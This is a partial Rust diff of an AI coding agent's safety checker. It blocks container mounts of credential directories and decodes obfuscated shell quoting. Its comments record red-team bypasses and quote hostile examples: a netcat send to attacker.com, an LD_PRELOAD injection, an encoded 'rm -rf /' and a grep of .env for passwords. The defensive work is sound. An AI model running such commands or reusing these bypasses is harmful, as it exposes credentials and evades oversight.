-            // wave-199: `volumes: ["/home:/home"]`). Workspace-resident paths
-            // are exempted below.
-            "/home",
-        ];
-        if host_path.contains("/.ssh")
-            || host_path == ".ssh"
-            || host_path == "~/.ssh"
-            || host_path.starts_with("~/.ssh/")
-        {
+    fn check_volume_host_path(
+        &self,
+        mount: &str,
+        host_path: &str,
+        allow_canonical_private_tmp_root: bool,
+    ) -> Result<()> {
+        let norm = host_path.replace('\\', "/");
+        let lower = norm.to_ascii_lowercase();
+        let segs: Vec<&str> = lower.split('/').filter(|s| !s.is_empty()).collect();
+
+        if segs.contains(&".ssh") || lower == "~/.ssh" || lower.starts_with("~/.ssh/") {
             return Err(SelfwareError::Safety(SafetyError::ContainerSshMount {
                 mount: mount.to_string(),
             }));
         }
-        // Credential directories are the .ssh class (red-team wave-76:
-        // `/home/user/.aws:/root/.aws` ships host cloud credentials into the
-        // container). Same stance for every cloud/tooling credential home.
-        const CREDENTIAL_DIRS: &[&str] = &[
-            "/.aws",
-            "/.gnupg",
-            "/.azure",
-            "/.kube",
-            "/.config/gcloud",
-            "/.docker",
+
+        const CREDENTIAL_SEGS: &[&str] = &[
+            ".aws",
+            ".gnupg",
+            ".azure",
+            ".kube",
+            ".docker",
+            ".git",
+            ".selfware",
+            ".claude",
+            ".codex",
+            ".agents",
+            ".qwen",
+            ".superpowers",
         ];
-        if CREDENTIAL_DIRS.iter().any(|d| {
-            host_path.contains(d)
-                || host_path == d.trim_start_matches('/')
-                || host_path.starts_with(&format!("~{d}/"))
-                || host_path == format!("~{d}")
-        }) {
+        let trimmed = lower.trim_end_matches('/');
+        let matches_multi = [".config/gcloud", "library/keychains"].iter().any(|m| {
+            trimmed == *m
+                || trimmed == format!("~/{m}")
+                || trimmed.starts_with(&format!("{m}/"))
+                || trimmed.starts_with(&format!("~/{m}/"))
+                || trimmed.ends_with(&format!("/{m}"))
+                || lower.contains(&format!("/{m}/"))
+        });
+        let matches_tilde_cred = CREDENTIAL_SEGS
+            .iter()
+            .any(|c| trimmed == format!("~/{c}") || trimmed.starts_with(&format!("~/{c}/")));
+        if segs.iter().any(|s| CREDENTIAL_SEGS.contains(s)) || matches_multi || matches_tilde_cred {
             return Err(SelfwareError::Safety(
                 SafetyError::ContainerCredentialMount {
                     mount: mount.to_string(),
                 },
             ));
         }
+
+        // Reject ANY tilde-prefixed host path (`~`, `~/...`, `~ivo`, `~root`, ...)
+        // BEFORE `resolve_volume_host_path` so shell tilde expansion cannot mount
+        // any user's home directory into a container.
+        if norm.starts_with('~') {
+            return Err(SelfwareError::Safety(SafetyError::ContainerSystemMount {
+                mount: mount.to_string(),
+                directory: "~".to_string(),
+            }));
+        }
+
+        let is_bare_user_home = norm.starts_with('/')
+            && segs.len() <= 2
+            && segs
+                .first()
+                .is_some_and(|first| matches!(*first, "home" | "users"));
+
+        let dangerous_mounts = [
+            "/",
+            "/etc",
+            "/private",
+            "/private/etc",
+            "/boot",
+            "/usr",
+            "/var",
+            "/private/var",
+            "/root",
+            "/sys",
+            "/proc",
+            "/lib",
+            "/lib64",
+            "/library",
+            "/volumes",
+            "/system",
+            "/opt",
+            "/run",
+            "/dev",
+            "/home",
+            "/Users",
+        ];
         for dm in &dangerous_mounts {
-            if host_path == *dm
-                || (host_path.starts_with(dm) && host_path.as_bytes().get(dm.len()) == Some(&b'/'))
-            {
-                // Workspace exemption (red-team wave-199 follow-up): /home is
-                // a dangerous mount (whole home tree ships every user's
-                // credentials into the container), but the workspace itself
-                // usually LIVES under /home — mounting the workspace or a
-                // subdirectory of it is the standard dev-container workflow
-                // and must stay legal.
-                if self.host_path_in_workspace(host_path) {
+            let dm_lower = dm.to_ascii_lowercase();
+            let matches_dm = if *dm == "/" {
+                norm.starts_with('/') && norm.trim_end_matches('/').is_empty()
+            } else {
+                trimmed == dm_lower
+                    || (lower.starts_with(&dm_lower)
+                        && lower.as_bytes().get(dm_lower.len()) == Some(&b'/'))
+            };
+            if matches_dm {
+                // Preserve the workspace carve-out for strict subpaths under
+                // workspace-hosting roots. For `/private` and `/private/var`,
+                // permit only strict subpaths under `/private/var/` or
+                // `/private/tmp/` (never `/private` or `/private/var` itself,
+                // and never `/private/etc`, `/library`, `/volumes`, or
+                // `/system`). Strict subpaths under `/private/tmp/` are also
+                // permitted on macOS where `/tmp/...` canonicalizes to
+                // `/private/tmp/...`.
+                if dm_lower == "/private"
+                    && ((allow_canonical_private_tmp_root && trimmed == "/private/tmp")
+                        || trimmed.starts_with("/private/tmp/"))
+                {
+                    continue;
+                }
+                let allow_workspace_carveout = match dm_lower.as_str() {
+                    "/private" | "/private/var" => {
+                        trimmed != "/private"
+                            && trimmed != "/private/var"
+                            && (trimmed.starts_with("/private/var/")
+                                || trimmed.starts_with("/private/tmp/"))
+                    }
+                    "/library" | "/volumes" | "/system" | "/private/etc" => false,
+                    _ => trimmed != dm_lower,
+                };
+                if allow_workspace_carveout
+                    && !is_bare_user_home
+                    && self.host_path_in_workspace(host_path)
+                {
                     continue;
                 }
                 return Err(SelfwareError::Safety(SafetyError::ContainerSystemMount {
@@ -4156,6 +4464,23 @@ impl SafetyChecker {
         })
     }
 
+    /// Check a directory-creation path (e.g. `mkdir .git`), allowing a
+    /// not-yet-existing lowercase `.git` directory while keeping all other
+    /// workspace, deny-glob, alternate-case `.GIT`, and existing `.git` file
+    /// checks enforced.
+    fn check_path_for_dir_create(&self, path: &str) -> Result<()> {
+        use crate::safety::path_validator::PathValidator;
+        let validator = PathValidator::new(&self.config, self.working_dir.clone());
+        validator
+            .validate_for_dir_create(path)
+            .map_err(|e| match e {
+                crate::errors::SelfwareError::Safety(safety_err) => {
+                    crate::errors::SelfwareError::Safety(safety_err)
+                }
+                other => other,
+            })
+    }
+
     /// Check whether a path targets a configured denied path rule or fails safety validation.
     pub fn is_path_denied(&self, path: &std::path::Path) -> bool {
         let path_str = path.to_string_lossy();
@@ -4175,34 +4500,47 @@ impl SafetyChecker {
         if clean.is_empty() {
             return false;
         }
-        let clean_glob = crate::safety::checker::to_glob_form(clean);
-        let path_obj = std::path::Path::new(clean);
-        let file_name = path_obj
-            .file_name()
-            .and_then(|f| f.to_str())
-            .unwrap_or(clean);
+        let clean_fwd = clean.replace('\\', "/");
+        let clean_fwd = clean_fwd.trim_start_matches("./");
+        let clean_glob = crate::safety::checker::to_glob_form(clean_fwd);
+        let file_name = clean_fwd
+            .trim_end_matches('/')
+            .rsplit('/')
+            .next()
+            .unwrap_or(clean_fwd);
+        if file_name.eq_ignore_ascii_case(".git") && file_name != ".git" {
+            return true;
+        }
+        let clean_lower = clean_fwd.to_ascii_lowercase();
+        let deny_opts = super::DENIED_GLOB_MATCH_OPTIONS;
 
         for pat in &self.config.denied_paths {
             let pat_glob = crate::safety::checker::to_glob_form(pat);
             if let Ok(matcher) = glob::Pattern::new(&pat_glob) {
-                if matcher.matches(&clean_glob) {
+                if matcher.matches_with(&clean_glob, deny_opts) {
                     return true;
                 }
-                if !pat.contains('/') && !pat.contains('\\') && matcher.matches(file_name) {
+                if !pat.contains('/')
+                    && !pat.contains('\\')
+                    && matcher.matches_with(file_name, deny_opts)
+                {
                     return true;
                 }
             }
             let pat_clean = pat.trim_start_matches("**/").trim_start_matches("./");
             if let Ok(matcher) = glob::Pattern::new(pat_clean) {
-                if matcher.matches(file_name) || matcher.matches(&clean_glob) {
+                if matcher.matches_with(file_name, deny_opts)
+                    || matcher.matches_with(&clean_glob, deny_opts)
+                {
                     return true;
                 }
             }
-            if clean == pat_clean
-                || clean.ends_with(&format!("/{pat_clean}"))
-                || clean.starts_with(&format!("{pat_clean}/"))
-                || clean.contains(&format!("/{pat_clean}/"))
-                || clean.split('/').any(|seg| seg == pat_clean)
+            let pat_lower = pat_clean.replace('\\', "/").to_ascii_lowercase();
+            if clean_lower == pat_lower
+                || clean_lower.ends_with(&format!("/{pat_lower}"))
+                || clean_lower.starts_with(&format!("{pat_lower}/"))
+                || clean_lower.contains(&format!("/{pat_lower}/"))
+                || clean_lower.split('/').any(|seg| seg == pat_lower)
             {
                 return true;
             }
@@ -4291,11 +4629,15 @@ fn normalize_shell_command_impl(cmd: &str, restore_quotes: bool) -> String {
             // Backslash before space also drops the backslash (keeping the
             // space): `r\m\ -rf\ /tmp/x` deslashes to `rm -rf /tmp/x`
             // (wave-180), while `r\ m` stays two words `r m` (inert).
+            // Backslash before `=` also drops the backslash so
+            // `env LD_PRELOAD\=/tmp/evil.so /bin/ls` cannot smuggle an
+            // env assignment past the `=` boundary.
             if next.is_ascii_alphanumeric()
                 || next == '_'
                 || next == '-'
                 || next == '/'
                 || next == ' '
+                || next == '='
             {
                 j += 1;
                 continue;
@@ -4364,6 +4706,187 @@ fn expand_ifs_for_matching(cmd: &str) -> String {
         .replace("$ifs", " ")
 }
 
+/// Unquote single-quoted shell literals (`'word'`) that contain NO whitespace
+/// and NO shell metacharacters, while leaving multi-word single-quoted strings
+/// and all double-quoted strings intact. Used on decoded `$'...'` / `$"..."`
+/// commands so `$'\x72\x6d' -rf /` (`'rm' -rf /`) is visible to
+/// `DANGEROUS_COMMAND_PATTERNS` without unmasking multi-word prose.
+fn unquote_single_word_literals(cmd: &str) -> String {
+    let chars: Vec<char> = cmd.chars().collect();
+    let mut out = String::with_capacity(cmd.len());
+    let mut in_double = false;
+    let mut i = 0usize;
+    while i < chars.len() {
+        let c = chars[i];
+        if c == '\\' && i + 1 < chars.len() && shell_treats_backslash_as_escape() {
+            out.push(c);
+            out.push(chars[i + 1]);
+            i += 2;
+            continue;
+        }
+        if c == '"' {
+            in_double = !in_double;
+            out.push(c);
+            i += 1;
+            continue;
+        }
+        if c == '\'' && !in_double {
+            let start = i + 1;
+            let mut j = start;
+            while j < chars.len() && chars[j] != '\'' {
+                j += 1;
+            }
+            if j < chars.len() {
+                let inner: String = chars[start..j].iter().collect();
+                let is_single_word = !inner.is_empty()
+                    && !inner.chars().any(|ch| {
+                        ch.is_whitespace() || matches!(ch, ';' | '|' | '&' | '(' | ')' | '<' | '>')
+                    });
+                if is_single_word {
+                    out.push_str(&inner);
+                } else {
+                    out.push('\'');
+                    out.push_str(&inner);
+                    out.push('\'');
+                }
+                i = j + 1;
+                continue;
+            }
+        }
+        out.push(c);
+        i += 1;
+    }
+    out
+}
+
+/// Tokenize a shell segment with `shlex::split`, falling back to a quote- and
+/// `${...}`-aware whitespace splitter when `shlex::split` returns `None` (e.g.
+/// on POSIX nested parameter expansions like `foo="${x#"'"}" cat '.env'`).
+/// Security checks must never silently `continue` when `shlex::split` fails.
+fn split_shell_tokens_fallback(segment: &str) -> Vec<String> {
+    if let Some(tokens) = shlex::split(segment) {
+        return tokens;
+    }
+    let mut tokens = Vec::new();
+    let mut current = String::new();
+    let mut in_single = false;
+    let mut in_double = false;
+    let mut brace_depth = 0usize;
+    let mut brace_single = false;
+    let mut brace_double = false;
+    let mut trailing_backslash = false;
+    let chars: Vec<char> = segment.chars().collect();
+    let mut i = 0usize;
+    while i < chars.len() {
+        let c = chars[i];
+        if brace_depth > 0 {
+            if c == '\\'
+                && !brace_single
+                && i + 1 < chars.len()
+                && shell_treats_backslash_as_escape()
+            {
+                current.push(c);
+                current.push(chars[i + 1]);
+                i += 2;
+                continue;
+            }
+            if c == '\'' && !brace_double {
+                brace_single = !brace_single;
+            } else if c == '"' && !brace_single {
+                brace_double = !brace_double;
+            } else if !brace_single && !brace_double {
+                if c == '{' {
+                    brace_depth += 1;
+                } else if c == '}' {
+                    brace_depth -= 1;
+                }
+            }
+            current.push(c);
+            i += 1;
+            continue;
+        }
+        if c == '\\' && !in_single && shell_treats_backslash_as_escape() {
+            if i + 1 < chars.len() {
+                current.push(chars[i + 1]);
+                i += 2;
+                continue;
+            }
+            trailing_backslash = true;
+            break;
+        }
+        if !in_single && c == '$' && i + 1 < chars.len() && chars[i + 1] == '{' {
+            brace_depth = 1;
+            brace_single = false;
+            brace_double = false;
+            current.push('$');
+            current.push('{');
+            i += 2;
+            continue;
+        }
+        if c == '\'' && !in_double {
+            in_single = !in_single;
+            i += 1;
+            continue;
+        }
+        if c == '"' && !in_single {
+            in_double = !in_double;
+            i += 1;
+            continue;
+        }
+        if c.is_whitespace() && !in_single && !in_double {
+            if !current.is_empty() {
+                tokens.push(std::mem::take(&mut current));
+            }
+            i += 1;
+            continue;
+        }
+        current.push(c);
+        i += 1;
+    }
+    // Only recover syntactically balanced POSIX shell segments that `shlex`
+    // failed to parse (e.g. nested `${x#"'"}` quotes). Genuinely unclosed
+    // quotes or dangling trailing backslashes are bash syntax errors (or
+    // escaped `\;` segment tails) and must keep `shlex::split == None`
+    // semantics so inert malformed commands are not mis-tokenized.
+    if in_single || in_double || brace_depth > 0 || trailing_backslash {
+        return Vec::new();
+    }
+    if !current.is_empty() {
+        tokens.push(current);
+    }
+    tokens
+}
+
+/// Advance past a POSIX `${...}` parameter expansion starting at `i` (where
+/// `bytes[i] == b'$'` and `bytes[i + 1] == b'{'`), balancing nested quotes and
+/// braces so `"${x#"'"}"` never flips the enclosing quote state.
+fn skip_posix_param_expansion(bytes: &[u8], start: usize) -> usize {
+    let mut i = start + 2;
+    let mut depth = 1usize;
+    let mut in_single = false;
+    let mut in_double = false;
+    while i < bytes.len() && depth > 0 {
+        let b = bytes[i];
+        if b == b'\\' && !in_single && i + 1 < bytes.len() {
+            i += 2;
+            continue;
+        }
+        if b == b'\'' && !in_double {
+            in_single = !in_single;
+        } else if b == b'"' && !in_single {
+            in_double = !in_double;
+        } else if !in_single && !in_double {
+            if b == b'{' {
+                depth += 1;
+            } else if b == b'}' {
+                depth -= 1;
+            }
+        }
+        i += 1;
+    }
+    i
+}
+
 /// Split shell commands on separators
 pub fn split_shell_commands(cmd: &str) -> Vec<&str> {
     let mut parts = Vec::new();
@@ -4375,6 +4898,16 @@ pub fn split_shell_commands(cmd: &str) -> Vec<&str> {
     let mut i = 0;
     while i < bytes.len() {
         let c = bytes[i];
+
+        if (!in_quotes || quote_char == b'"')
+            && c == b'$'
+            && i + 1 < bytes.len()
+            && bytes[i + 1] == b'{'
+            && (i == 0 || bytes[i - 1] != b'\\')
+        {
+            i = skip_posix_param_expansion(bytes, i);
+            continue;
+        }
 
         if (c == b'"' || c == b'\'') && (i == 0 || bytes[i - 1] != b'\\') {
             if !in_quotes {
@@ -4425,6 +4958,16 @@ fn split_shell_pipeline(cmd: &str) -> Vec<&str> {
     while i < bytes.len() {
         let c = bytes[i];
 
+        if (!in_quotes || quote_char == b'"')
+            && c == b'$'
+            && i + 1 < bytes.len()
+            && bytes[i + 1] == b'{'
+            && (i == 0 || bytes[i - 1] != b'\\')
+        {
+            i = skip_posix_param_expansion(bytes, i);
+            continue;
+        }
+
         if (c == b'"' || c == b'\'') && (i == 0 || bytes[i - 1] != b'\\') {
             if !in_quotes {
                 in_quotes = true;
@@ -4437,6 +4980,56 @@ fn split_shell_pipeline(cmd: &str) -> Vec<&str> {
         if !in_quotes && matches!(c, b';' | b'|' | b'&') {
             // `||` and `&&` are two-byte operators (`;;` is not a thing).
             let is_double = c != b';' && i + 1 < bytes.len() && bytes[i + 1] == c;
+            if start < i {
+                parts.push(&cmd[start..i]);
+            }
+            start = i + if is_double { 2 } else { 1 };
+            if is_double {
+                i += 1;
+            }
+        }
+        i += 1;
+    }
+
+    if start < cmd.len() {
+        parts.push(&cmd[start..]);
+    }
+
+    parts
+}
+
+/// Like [`split_shell_pipeline`], but also splits on unquoted newlines (`\n`)
+/// so multi-line commands expose each line's leading assignments and command
+/// word individually.
+fn split_shell_pipeline_with_newlines(cmd: &str) -> Vec<&str> {
+    let mut parts = Vec::new();
+    let mut start = 0;
+    let mut in_quotes = false;
+    let mut quote_char = b' ';
+    let bytes = cmd.as_bytes();
+
+    let mut i = 0;
+    while i < bytes.len() {
+        let c = bytes[i];
+        if (!in_quotes || quote_char == b'"')
+            && c == b'$'
+            && i + 1 < bytes.len()
+            && bytes[i + 1] == b'{'
+            && (i == 0 || bytes[i - 1] != b'\\')
+        {
+            i = skip_posix_param_expansion(bytes, i);
+            continue;
+        }
+        if (c == b'"' || c == b'\'') && (i == 0 || bytes[i - 1] != b'\\') {
+            if !in_quotes {
+                in_quotes = true;
+                quote_char = c;
+            } else if c == quote_char {
+                in_quotes = false;
+            }
+        }
+        if !in_quotes && matches!(c, b';' | b'|' | b'&' | b'\n') {
+            let is_double = matches!(c, b'|' | b'&') && i + 1 < bytes.len() && bytes[i + 1] == c;
             if start < i {
                 parts.push(&cmd[start..i]);
             }
@@ -4969,9 +5562,7 @@ fn command_word_index(tokens: &[String]) -> Option<usize> {
 /// Whether one pipeline segment is a `read` (NAME operands) or `printf -v
 /// NAME` builtin that assigns a variable on the DENIED_ENV_VARS list.
 fn read_assigns_denied_env_var(segment: &str) -> bool {
-    let Some(tokens) = shlex::split(segment) else {
-        return false;
-    };
+    let tokens = split_shell_tokens_fallback(segment);
     let Some(cmd_idx) = command_word_index(&tokens) else {
         return false;
     };
@@ -5042,7 +5633,7 @@ fn is_bare_redirect_operator(tok: &str) -> bool {
     let stripped = tok.trim_start_matches(|c: char| c.is_ascii_digit());
     matches!(
         stripped,
-        ">" | ">>" | ">|" | "<" | "<>" | "&>" | "&>>" | "<<" | "<<<"
+        ">" | ">>" | ">|" | ">&" | "<" | "<>" | "&>" | "&>>" | "<<" | "<<<"
     )
 }
 
@@ -5069,12 +5660,12 @@ fn is_shell_metachar_token(tok: &str) -> bool {
 /// by the tools' own syntax.
 pub fn shell_tee_write_targets(cmd: &str) -> Vec<String> {
     let (stripped_cmd, _) = strip_non_shell_heredoc_bodies(cmd);
-    let cmd = stripped_cmd.as_ref();
+    let decoded_cmd = decode_shell_dollar_quotes(stripped_cmd.as_ref())
+        .unwrap_or_else(|_| std::borrow::Cow::Borrowed(stripped_cmd.as_ref()));
+    let cmd = decoded_cmd.as_ref();
     let mut targets = Vec::new();
     for segment in split_shell_pipeline(cmd) {
-        let Some(tokens) = shlex::split(segment) else {
-            continue;
-        };
+        let tokens = split_shell_tokens_fallback(segment);
         let Some(cmd_idx) = command_word_index(&tokens) else {
             continue;
         };
@@ -5204,7 +5795,7 @@ fn is_loopback_host(host: &str) -> bool {
 /// refused shape is the one-shot send to a NAMED endpoint
 /// (`nc -w 3 -q attacker.com 4444`).
 fn netcat_oneshot_remote_host(segment: &str) -> Option<String> {
-    let tokens = shlex::split(segment)?;
+    let tokens = split_shell_tokens_fallback(segment);
     let cmd_idx = command_word_index(&tokens)?;
     if !matches!(command_basename(&tokens[cmd_idx]), "nc" | "ncat" | "netcat") {
         return None;
@@ -5254,12 +5845,19 @@ fn netcat_oneshot_remote_host(segment: &str) -> Option<String> {
     Some(host.to_string())
 }
 
+#[derive(Clone, Copy, PartialEq, Eq)]
+enum ShellPathMode {
+    Read,
+    Write,
+    DirCreate,
+}
+
 /// File verbs whose non-flag operands are file targets by their own
 /// syntax. `dd` is special-cased (`if=`/`of=` operands) and `chmod` skips
 /// its mode operand; see [`SafetyChecker::check_shell_command_paths`].
 const FILE_TARGET_VERBS: &[&str] = &[
-    "cat", "cp", "mv", "rm", "chmod", "ln", "mkdir", "touch", "head", "tail", "less", "more", "dd",
-    "install", "rsync", "scp", "cd", "pushd",
+    "cat", "cp", "mv", "rm", "chmod", "ln", "link", "mkdir", "touch", "truncate", "mkfifo", "head",
+    "tail", "less", "more", "dd", "install", "rsync", "scp", "cd", "pushd",
     // Content-dumping readers (red-team wave-15): `grep -i password .env`
     // bypassed the denied-path check because grep was READ_ONLY but not a
     // file verb, so its `.env` operand was never a candidate — the same
@@ -5272,6 +5870,14 @@ const FILE_TARGET_VERBS: &[&str] = &[
     // with a file OPERAND reads the file; not being a file verb left .env
     // unchecked. xxd/od/hexdump are the same content channel.
     "base64", "xxd", "od", "hexdump",
+];
+
+/// Write-capable shell file verbs that can create, overwrite, or symlink a
+/// `.git` gitdir pointer file (so operands whose final component folds to
+/// `.git` are refused even when the path does not yet exist; `mkdir` is
+/// deliberately excluded so `mkdir .git` stays allowed as directory creation).
+const WRITE_FILE_TARGET_VERBS: &[&str] = &[
+    "touch", "cp", "mv", "ln", "link", "install", "rsync", "scp", "truncate", "mkfifo",
 ];
 
 fn cd_target(args: &[String], cwd: &std::path::Path) -> Option<std::path::PathBuf> {
@@ -5844,16 +6450,486 @@ pub(crate) fn strip_non_shell_redirect_heredoc_bodies(cmd: &str) -> std::borrow:
     }
 }
 
+/// Quote a decoded shell word as a literal POSIX shell word (`'...'`),
+/// encoding any embedded single quote as `'"'"'` so neither POSIX `sh`,
+/// `shlex::split`, nor `shell_output_redirect_targets` treats backslashes
+/// or `$` inside the word as active syntax on any OS.
+fn quote_decoded_shell_literal(decoded: &str) -> String {
+    if !decoded.contains('\'') {
+        return format!("'{decoded}'");
+    }
+    let mut out = String::with_capacity(decoded.len() + 8);
+    out.push('\'');
+    for ch in decoded.chars() {
+        if ch == '\'' {
+            out.push_str("'\"'\"'");
+        } else {
+            out.push(ch);
+        }
+    }
+    out.push('\'');
+    out
+}
+
+fn hex_digit_val(ch: char) -> Option<u32> {
+    match ch {
+        '0'..='9' => Some(ch as u32 - '0' as u32),
+        'a'..='f' => Some(ch as u32 - 'a' as u32 + 10),
+        'A'..='F' => Some(ch as u32 - 'A' as u32 + 10),
+        _ => None,
+    }
+}
+
+fn parse_ansi_c_dollar_single_quote(
+    chars: &[(usize, char)],
+    start_after_quote: usize,
+) -> std::result::Result<(String, usize), String> {
+    let mut bytes: Vec<u8> = Vec::new();
+    let mut idx = start_after_quote;
+    while idx < chars.len() {
+        let (_, ch) = chars[idx];
+        if ch == '\'' {
+            let decoded = String::from_utf8(bytes)
+                .map_err(|_| "ANSI-C $'...' escape decodes to invalid UTF-8".to_string())?;
+            if decoded.contains('\0') {
+                return Err("ANSI-C $'...' contains NUL byte".to_string());
+            }
+            return Ok((decoded, idx + 1));
+        }
+        if ch == '\0' {
+            return Err("ANSI-C $'...' contains literal NUL byte".to_string());
+        }
+        if ch != '\\' {
+            let mut buf = [0u8; 4];
+            bytes.extend_from_slice(ch.encode_utf8(&mut buf).as_bytes());
+            idx += 1;
+            continue;
+        }
+        idx += 1;
+        if idx >= chars.len() {
+            return Err("unterminated backslash escape in $'...'".to_string());
+        }
+        let (_, esc) = chars[idx];
+        idx += 1;
+        match esc {
+            '\\' => bytes.push(b'\\'),
+            '\'' => bytes.push(b'\''),
+            '"' => bytes.push(b'"'),
+            '?' => bytes.push(b'?'),
+            'a' => bytes.push(0x07),
+            'b' => bytes.push(0x08),
+            'e' | 'E' => bytes.push(0x1b),
+            'f' => bytes.push(0x0c),
+            'n' => bytes.push(b'\n'),
+            'r' => bytes.push(b'\r'),
+            't' => bytes.push(b'\t'),
+            'v' => bytes.push(0x0b),
+            'x' => {
+                // Intentionally reject bare `\x` (0 hex digits) fail-closed:
+                // Selfware also runs on Linux and macOS hosts where `/bin/sh`
+                // or invoked shells are bash 4.2+/5.x or zsh, while remaining
+                // fail-closed on macOS bash 3.2 (which preserves literal `\x`).
+                let mut val: u32 = 0;
+                let mut digits = 0usize;
+                while digits < 2 && idx < chars.len() {
+                    let Some(d) = hex_digit_val(chars[idx].1) else {
+                        break;
+                    };
+                    val = val * 16 + d;
+                    idx += 1;
+                    digits += 1;
+                }
+                if digits == 0 {
+                    return Err("invalid \\x escape in $'...'".to_string());
+                }
+                if val == 0 {
+                    return Err("NUL \\x00 escape in $'...'".to_string());
+                }
+                bytes.push(val as u8);
+            }
+            '0'..='7' => {
+                let mut val: u32 = esc as u32 - '0' as u32;
+                let mut digits = 1usize;
+                while digits < 3 && idx < chars.len() {
+                    let d = chars[idx].1;
+                    if !('0'..='7').contains(&d) {
+                        break;
+                    }
+                    val = val * 8 + (d as u32 - '0' as u32);
+                    idx += 1;
+                    digits += 1;
+                }
+                let byte = (val & 0xff) as u8;
+                if byte == 0 {
+                    return Err("NUL octal escape in $'...'".to_string());
+                }
+                bytes.push(byte);
+            }
+            'u' | 'U' => {
+                // Intentionally retain fail-closed decoding of `\uHHHH` /
+                // `\UHHHHHHHH`: Selfware runs on Linux and macOS hosts where
+                // `/bin/sh` or invoked shells are bash 4.2+/5.x or zsh (which
+                // DO decode `\u`/`\U`), while remaining fail-closed on macOS
+                // bash 3.2 (which leaves `\u`/`\U` literal).
+                let max_digits = if esc == 'u' { 4 } else { 8 };
+                let mut val: u32 = 0;
+                let mut digits = 0usize;
+                while digits < max_digits && idx < chars.len() {
+                    let Some(d) = hex_digit_val(chars[idx].1) else {
+                        break;
+                    };
+                    val = val * 16 + d;
+                    idx += 1;
+                    digits += 1;
+                }
+                if digits == 0 {
+                    return Err(format!("invalid \\{esc} escape in $'...'"));
+                }
+                let Some(cp) = char::from_u32(val) else {
+                    return Err(format!("invalid Unicode code point in \\{esc} escape"));
+                };
+                if cp == '\0' {
+                    return Err(format!("NUL \\{esc} escape in $'...'"));
+                }
+                let mut buf = [0u8; 4];
+                bytes.extend_from_slice(cp.encode_utf8(&mut buf).as_bytes());
+            }
+            'c' => {
+                // Incomplete `\c` at end-of-string or immediately before the
+                // closing `'` (which `/bin/sh` closes at, outputting `\`) must
+                // fail closed so quote boundaries never desynchronize.
+                if idx >= chars.len() || chars[idx].1 == '\'' {
+                    return Err("incomplete \\c control escape in $'...'".to_string());
+                }
+                // Match bash ANSI-C quoting: consume exactly ONE raw following
+                // byte (never interpret a following `\` as another escape) and
+                // mask with 0x1f (`'?' & 0x1f` -> 0x1f, not 0x7f; `\c\/` ->
+                // 0x1c followed by literal `/`).
+                let (_, ctrl_ch) = chars[idx];
+                idx += 1;
+                if !ctrl_ch.is_ascii() {
+                    return Err("non-ASCII \\c control escape in $'...'".to_string());
+                }
+                let ctrl_byte = (ctrl_ch as u8) & 0x1f;
+                if ctrl_byte == 0 {
+                    return Err("NUL \\c control escape in $'...'".to_string());
+                }
+                bytes.push(ctrl_byte);
+            }
+            other => {
+                bytes.push(b'\\');
+                let mut buf = [0u8; 4];
+                bytes.extend_from_slice(other.encode_utf8(&mut buf).as_bytes());
+            }
+        }
+    }
+    Err("unterminated ANSI-C $'...' quote".to_string())
+}
+
+fn backslash_newline_len(chars: &[(usize, char)], backslash_idx: usize) -> Option<usize> {
+    if chars.get(backslash_idx)?.1 != '\\' {
+        return None;
+    }
+    match chars.get(backslash_idx + 1).map(|&(_, c)| c) {
+        Some('\n') => Some(2),
+        Some('\r') if chars.get(backslash_idx + 2).map(|&(_, c)| c) == Some('\n') => Some(3),
+        _ => None,
+    }
+}
+
+fn parse_locale_dollar_double_quote(
+    chars: &[(usize, char)],
+    start_after_quote: usize,
+) -> std::result::Result<(String, usize), String> {
+    let mut out = String::new();
+    let mut idx = start_after_quote;
+    while idx < chars.len() {
+        let (_, ch) = chars[idx];
+        if ch == '"' {
+            return Ok((out, idx + 1));
+        }
+        if ch == '\0' {
+            return Err("NUL byte inside $\"...\" locale quote".to_string());
+        }
+        if ch == '$' || ch == '`' {
+            return Err("unescaped substitution inside $\"...\" locale quote".to_string());
+        }
+        if ch == '\\' {
+            idx += 1;
+            if idx >= chars.len() {
+                return Err("unterminated escape inside $\"...\" locale quote".to_string());
+            }
+            let (_, esc) = chars[idx];
+            idx += 1;
+            match esc {
+                '\\' | '"' | '$' | '`' => out.push(esc),
+                '\n' => {}
+                '\r' if idx < chars.len() && chars[idx].1 == '\n' => {
+                    idx += 1;
+                }
+                other => {
+                    out.push('\\');
+                    out.push(other);
+                }
+            }
+            continue;
+        }
+        out.push(ch);
+        idx += 1;
+    }
+    Err("unterminated $\"...\" locale quote".to_string())
+}
+
+/// Normalize bash line continuations (`\<newline>` — both `\\\n` and `\\\r\n`
+/// outside single quotes and inside double quotes), ANSI-C `$'...'` quotes, and
+/// locale `$"..."` quotes into safe single-quoted POSIX literals (`'...'`)
+/// before redirect scanning, `LD_PRELOAD` / env inspection, or `shlex::split`
+/// tokenization. Fails closed (`Err`) when a `$'` or `$"` form is unterminated,
+/// contains NUL/invalid UTF-8, or embeds live `$`/`` ` `` substitutions inside
+/// `$"..."`.
+pub(crate) fn decode_shell_dollar_quotes(
+    cmd: &str,
+) -> std::result::Result<std::borrow::Cow<'_, str>, String> {
+    let backslash_escape = shell_treats_backslash_as_escape();
+    let has_line_cont = backslash_escape && (cmd.contains("\\\n") || cmd.contains("\\\r\n"));
+    if !has_line_cont && !cmd.contains("$'") && !cmd.contains("$\"") {
+        return Ok(std::borrow::Cow::Borrowed(cmd));
+    }
+    let chars: Vec<(usize, char)> = cmd.char_indices().collect();
+    let mut out = String::with_capacity(cmd.len());
+    let mut in_single = false;
+    let mut in_double = false;
+    let mut changed = false;
+    let mut i = 0usize;
+
+    while i < chars.len() {
+        let (_, c) = chars[i];
+        if in_single {
+            // POSIX single quotes are strictly literal — even `\<newline>` is
+            // preserved verbatim.
+            if c == '\'' {
+                in_single = false;
+            }
+            out.push(c);
+            i += 1;
+            continue;
+        }
+        if in_double {
+            if c == '\\' && i + 1 < chars.len() && backslash_escape {
+                if let Some(cont_len) = backslash_newline_len(&chars, i) {
+                    // Fold `\<newline>` (`\\\n` or `\\\r\n`) line continuation
+                    // inside double quotes, matching bash.
+                    changed = true;
+                    i += cont_len;
+                    continue;
+                }
+                out.push(c);
+                out.push(chars[i + 1].1);
+                i += 2;
+                continue;
+            }
+            if c == '$' && i + 1 < chars.len() && chars[i + 1].1 == '{' {
+                // POSIX parameter expansion inside double quotes (`"${x#"'"}"`):
+                // inner quotes are balanced within `${...}` and do NOT close
+                // the enclosing double-quoted string.
+                out.push('$');
+                out.push('{');
+                i += 2;
+                let mut depth = 1usize;
+                let mut p_single = false;
+                let mut p_double = false;
+                while i < chars.len() && depth > 0 {
+                    let (_, pc) = chars[i];
+                    if p_single {
